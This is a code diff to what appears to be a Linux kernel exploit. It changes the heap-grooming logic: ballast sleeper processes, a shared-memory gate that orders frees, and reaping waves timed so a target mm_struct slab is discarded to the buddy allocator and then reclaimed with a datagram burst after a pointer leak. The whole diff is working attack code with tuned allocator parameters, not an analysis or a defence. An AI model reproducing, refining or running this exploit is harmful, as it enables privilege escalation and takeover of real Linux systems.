@@ -67,7 +67,9 @@ static int g_trig_delay_ms = 0; /* delay in trigger thread after stamp before sc
 static int g_s3_waiter_cpu = 2; /* waiter thread T CPU (default 2) */
 static int g_s3_drain_loops = 8; /* getpid drain loops before stamping */
 static int g_verify_s = 0;      /* safe owner=0 probe: verify page S is ours before oracle */
-static int g_keep_partial = 0;  /* leave 1 pre sleeper per slab (keep nr_partial>=min_partial) */
+static int g_keep_partial = 0;  /* ballast sleepers: keep >=14 partial mm slabs on node list */
+static pid_t *g_bpids = NULL;
+static int g_bn = 0;
 static int g_hold = 0;
 static int g_leak_cpu_set = 0;
 static int g_prefill = 1024;   /* pre-wave1 dgrams to drain kmalloc-4096 */
@@ -1338,14 +1340,22 @@ int main(int argc, char **argv) {
     /* ---- 2+3+4. leak child + post sleepers, retry on rejection ------- */
     int post_start = npids;
     uint64_t mm = 0;
+    volatile int *kgate = mmap(NULL, 4096, PROT_READ | PROT_WRITE,
+                              MAP_SHARED | MAP_ANONYMOUS, -1, 0);
+    if (kgate == MAP_FAILED) kgate = NULL;
     for (int attempt = 0; attempt < 3; attempt++) {
         memset(o, 0, 4096);
+        if (kgate) kgate[0] = kgate[1] = 0;
         pid_t leak = fork();
         if (leak == 0) {
             ks_worker(o);
-            /* Free the mm on the parent's CPU so its slab freezes onto the
-               same per-CPU cpu_partial list as all sleeper frees. */
+            /* Hold our mm (and S slab full) until the parent has forked the
+             * ballast sleepers, so ballast can never land in S slab. */
             pin_cpu(g_parent_cpu);
+            if (kgate) {
+                kgate[0] = 1;
+                while (!kgate[1]) pause();
+            }
             _exit(0);
         }
         if (leak <= 0) { printf("[rc] fork leak failed errno=%d\n", errno); break; }
@@ -1361,6 +1371,24 @@ int main(int argc, char **argv) {
         fflush(stdout);
         int lw = 0;
         while (!o->done && lw++ < 180000) usleep(1000);
+        /* Wait until the leak child is parked at the gate (mm still allocated,
+         * S slab still full), then fork ballast thoroughly clear of S. */
+        for (int gw = 0; kgate && gw < 3000 && !kgate[0]; gw++) usleep(1000);
+        if (g_keep_partial && !g_bpids) {
+            int bn_max = (int)MM_OBJS * 16;
+            g_bpids = calloc((size_t)bn_max, sizeof(pid_t));
+            if (g_bpids) {
+                for (int i = 0; i < bn_max; i++) {
+                    pid_t p = fork_sleeper();
+                    if (p <= 0) break;
+                    g_bpids[g_bn++] = p;
+                }
+                printf("[rc] ballast sleepers=%d t=%llums\n", g_bn,
+                       (unsigned long long)(now_ms() - t0));
+                fflush(stdout);
+            }
+        }
+        if (kgate) kgate[1] = 1;
         waitpid(leak, NULL, 0);
         if (o->done && o->mm && o->model_ok == 1) { mm = o->mm; break; }
         printf("[rc] leak attempt %d rejected (done=%d model_ok=%d ncons=%d) -> retry\n",
@@ -1442,20 +1470,7 @@ int main(int argc, char **argv) {
      * -> S returns to buddy (LIFO head). */
     uint64_t tfree = now_ms();
     int pre_n_actual = post_start;
-    if (g_keep_partial) {
-        /* Keep one sleeper alive per pre slab so the node partial list stays
-         * >= mm_cachep min_partial; then freeing S's slab in wave2 hits the
-         * discard_slab() path deterministically (returns S to buddy). */
-        for (int i = 0; i < pre_n_actual; i++) {
-            if ((i % (int)MM_OBJS) == (int)MM_OBJS - 1) continue;
-            if (pids[i] <= 0) continue;
-            kill(pids[i], SIGKILL);
-            waitpid(pids[i], NULL, 0);
-            pids[i] = -1;
-        }
-    } else {
-        kill_reap_seq(pids, pre_n_actual);
-    }
+    kill_reap_seq(pids, pre_n_actual);
     printf("[rc] wave1 (pre) reaped %d t=%llums (%llums)\n", pre_n_actual,
            (unsigned long long)(now_ms() - t0),
            (unsigned long long)(now_ms() - tfree));
@@ -1474,10 +1489,58 @@ int main(int argc, char **argv) {
         fflush(stdout);
     }
     uint64_t tw2 = now_ms();
-    kill_reap_seq(pids + pre_n_actual, npids - pre_n_actual);
-    printf("[rc] wave2 (post) reaped %d t=%llums (kill+reap %llums)\n",
-           npids - pre_n_actual, (unsigned long long)(now_ms() - t0),
-           (unsigned long long)(now_ms() - tw2));
+    if (g_keep_partial && g_bpids && g_bn > 0) {
+        /* The leak child's mm sat at object j of S; the first (35 - j) post
+         * sleepers filled the rest of S.  Free everything else first, then
+         * build node-partial ballast right before S empties, then free the
+         * S slab's posts last so S hits discard_slab() immediately. */
+        int post_total = npids - pre_n_actual;
+        int j = (int)(mm_off / MM_STRIDE);
+        if (j >= (int)MM_OBJS) j = (int)MM_OBJS - 1;
+        int rS = (int)MM_OBJS - 1 - j;
+        if (rS > post_total) rS = post_total;
+        if (rS < 0) rS = 0;
+        /* 1) non-S post slabs, reverse order */
+        for (int i = post_total - 1; i >= rS; i--) {
+            pid_t p = pids[pre_n_actual + i];
+            if (p <= 0) continue;
+            kill(p, SIGKILL);
+            waitpid(p, NULL, 0);
+            pids[pre_n_actual + i] = -1;
+        }
+        /* 2) partialize 16 ballast slabs (1 free object each, 35 live):
+         *    freeze -> put_cpu_partial crosses cpu_partial=13 -> one
+         *    unfreeze_partials drain -> 14 slabs (inuse=35) go to node
+         *    partial list -> nr_partial >= min_partial=5 */
+        int bk = 0;
+        for (int i = 0; i < g_bn && bk < 16; i += (int)MM_OBJS) {
+            pid_t p = g_bpids[i];
+            if (p <= 0) continue;
+            kill(p, SIGKILL);
+            waitpid(p, NULL, 0);
+            g_bpids[i] = -1;
+            bk++;
+        }
+        printf("[rc] ballast partialized=%d t=%llums\n", bk,
+               (unsigned long long)(now_ms() - t0));
+        fflush(stdout);
+        /* 3) S-slab posts last: S empties on the final free -> discard */
+        for (int i = rS - 1; i >= 0; i--) {
+            pid_t p = pids[pre_n_actual + i];
+            if (p <= 0) continue;
+            kill(p, SIGKILL);
+            waitpid(p, NULL, 0);
+            pids[pre_n_actual + i] = -1;
+        }
+        printf("[rc] wave2 (post) reaped %d s_posts=%d j=%d t=%llums (kill+reap %llums)\n",
+               post_total, rS, j, (unsigned long long)(now_ms() - t0),
+               (unsigned long long)(now_ms() - tw2));
+    } else {
+        kill_reap_seq(pids + pre_n_actual, npids - pre_n_actual);
+        printf("[rc] wave2 (post) reaped %d t=%llums (kill+reap %llums)\n",
+               npids - pre_n_actual, (unsigned long long)(now_ms() - t0),
+               (unsigned long long)(now_ms() - tw2));
+    }
     fflush(stdout);
 
     /* ---- 7. burst dgrams right after the free -> claim S in a fresh slab */
